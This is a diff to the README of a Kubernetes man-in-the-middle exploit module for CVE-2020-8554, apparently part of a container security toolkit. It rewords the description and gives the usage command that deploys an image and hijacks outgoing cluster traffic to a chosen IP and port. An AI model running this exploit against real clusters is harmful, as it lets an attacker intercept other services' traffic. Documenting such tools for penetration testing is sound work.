@@ -1,6 +1,6 @@
 # Exploit: k8s-mitm-clusterip
 
-Exploit CVE-2020-8554: Man in the middle using ExternalIPs. 
+Exploit CVE-2020-8554: Man in the middle using ExternalIPs. It allows an attacker to intercept traffic that was intended for an external dependency.
 
 K8s中间人攻击(CVE-2020-8554)
 
@@ -15,7 +15,7 @@ See more in https://unit42.paloaltonetworks.com/cve-2020-8554/
 
 ## Usage
 
-First it will deploy <image> in cluster, then create a service to hijack its traffic and send to remote <ip>:<port>
+First it will deploy <image> in cluster, then create a service to hijack cluster traffic send to remote <ip>:<port>
 
 ```
 cdk run k8s-mitm-clusterip (default|anonymous|<service-account-token-path>) <image> <ip> <port>
@@ -27,13 +27,13 @@ anonymous: connect API server with user system:anonymous
 
 Exploit Options:
 image: target image to MITM hijack.
-ip: the remote IP to receive hijack traffic.
-port: send container:PORT traffic to remote IP:PORT 
+ip: target remote IP to hijack traffic.
+port: target remote PORT to hijack traffic.
 ```
 
 ## Example
 
-deploy image ubuntu in cluster and hijack its traffic from port 80 to remote 9.9.9.9:80  
+deploy image ubuntu in the cluster to hijack outgoing traffic to 9.9.9.9:80  
   
 ```
 ./cdk run k8s-mitm-clusterip default ubuntu 9.9.9.9 80
